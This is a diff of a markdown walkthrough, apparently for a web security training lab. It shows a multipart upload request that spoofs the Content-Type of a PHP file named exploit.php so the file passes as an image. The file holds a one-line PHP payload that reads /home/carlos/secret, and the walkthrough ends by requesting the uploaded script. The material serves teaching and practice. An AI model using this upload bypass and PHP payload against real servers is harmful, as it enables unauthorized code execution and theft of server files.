@@ -37,21 +37,21 @@
     6. On a duplicated POST request press `ea` to open and edit the request body.
     7. Edit the binary file
         ```diff
-        -----------------------------110021003736074269862781810296
-        Content-Disposition: form-data; name="avatar"; filename="exploit.php"
-      - Content-Type: text/plain
-      + Content-Type: image/png
+            -----------------------------110021003736074269862781810296
+            Content-Disposition: form-data; name="avatar"; filename="exploit.php"
+          - Content-Type: text/plain
+          + Content-Type: image/png
 
-        <?php echo file_get_contents('/home/carlos/secret'); ?>
-        -----------------------------110021003736074269862781810296
-        Content-Disposition: form-data; name="user"
+            <?php echo file_get_contents('/home/carlos/secret'); ?>
+            -----------------------------110021003736074269862781810296
+            Content-Disposition: form-data; name="user"
 
-        wiener
-        -----------------------------110021003736074269862781810296
-        Content-Disposition: form-data; name="csrf"
+            wiener
+            -----------------------------110021003736074269862781810296
+            Content-Disposition: form-data; name="csrf"
 
-        XdvzQpIziILt34TaP4GY1nLyFeFXhMhR
-        -----------------------------110021003736074269862781810296--
+            XdvzQpIziILt34TaP4GY1nLyFeFXhMhR
+            -----------------------------110021003736074269862781810296--
         ```
     8. Visit `/files/avatars/exploit.php`.
 
